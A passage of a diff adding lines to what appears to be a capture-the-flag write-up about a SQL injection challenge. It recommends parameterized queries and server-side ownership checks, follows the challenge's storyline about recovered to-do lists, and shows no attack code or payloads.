+<p>From a security perspective, the interesting part of this challenge is that authentication was not the only boundary that failed. The search functionality also allowed an authenticated user to retrieve another user&rsquo;s data. Parameterized queries would address the SQL injection vulnerabilities, while server-side ownership checks must ensure that every returned to-do item belongs to the authenticated user.</p>
+<p>Sparkle Redberry confirmed that both lists had been recovered. As it turns out, someone had been adding tasks to Tinsel&rsquo;s list, including rerouting a cryo-ice shipment, tidying inspection logs and confirming an urgent delivery before Christmas Eve. Apparently, recovering the lists was only the beginning of the story.</p>
+<p>Upon logging out from the todo portal a confirmation message was shown I have completed the objective:</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Confirmation"
+    src="/images/sql-injection-5.png"
+    ></figure>
+</p>
 
 <h2 class="relative group">NPC closing words
     <div id="npc-closing-words" class="anchor"></div>
